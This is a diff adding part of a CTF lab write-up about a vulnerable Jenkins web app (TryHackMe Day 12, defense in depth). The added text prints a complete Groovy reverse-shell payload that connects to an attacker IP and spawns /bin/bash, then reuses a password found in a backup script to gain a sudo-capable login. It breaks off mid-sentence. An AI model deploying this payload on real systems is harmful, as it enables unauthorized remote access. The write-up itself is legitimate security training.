@@ -567,9 +567,31 @@ Pass-the-hash attacks require that a password hash is obtained for a user. Our f
 This could have been prevented by imposing more strict permissions on user objects. In this case, we found a user with the `GenericWrite` permission. If the user account did not have this permission, we would not have been able to simulate adding a malicious device, which updated the `msDS-KeyCredentialLink` attribute in our favor.
 
 # Day 12 - Sleighing Threats, One Layer at a Time (Defense In Depth)
+In this challenge, we explore a vulnerable webapp and secure it via multiple measures.
 
+I can access the webapp by browsing to port 8080 on the THM machine.
 
+![image](https://github.com/JoeyTaubert/Cyber-CTFs/assets/71150744/145de269-8ae0-452e-b25a-3aa43d425dd9)
 
+After poking around, there is a "Script Console" that will allow us to execute Groovy code, which is related to Java. The intent is to execute some code that will connect to our netcat listener and create the reverse shell connection:
+```
+String host="10.6.121.57";
+int port=6996;
+String cmd="/bin/bash";
+Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
+```
+
+You can see that I have executed some simple commands, `id` and `whoami`, to verify connectivity:
+
+![image](https://github.com/JoeyTaubert/Cyber-CTFs/assets/71150744/f154d625-9927-4bf2-9b37-a581ae56654b)
+>💡 We now have a foothold with the Jenkins user
+
+The next step is to look around at what resides on the system. The main artifact to note is `backup.sh` found in `/opt/scripts`. 
+
+![image](https://github.com/JoeyTaubert/Cyber-CTFs/assets/71150744/73b35570-9dee-4d43-88cb-f43a638db1e1)
+>💡 You can see the password is `13_1n_33`, which is used to `scp` a file to `/home/tracy/backups`
+
+Now, I log into the machine directly with tracy's credentials. After issuing the `id` command, I can see that tracy is in the sudo group. I can also see what 
 
 ## TLDR
 
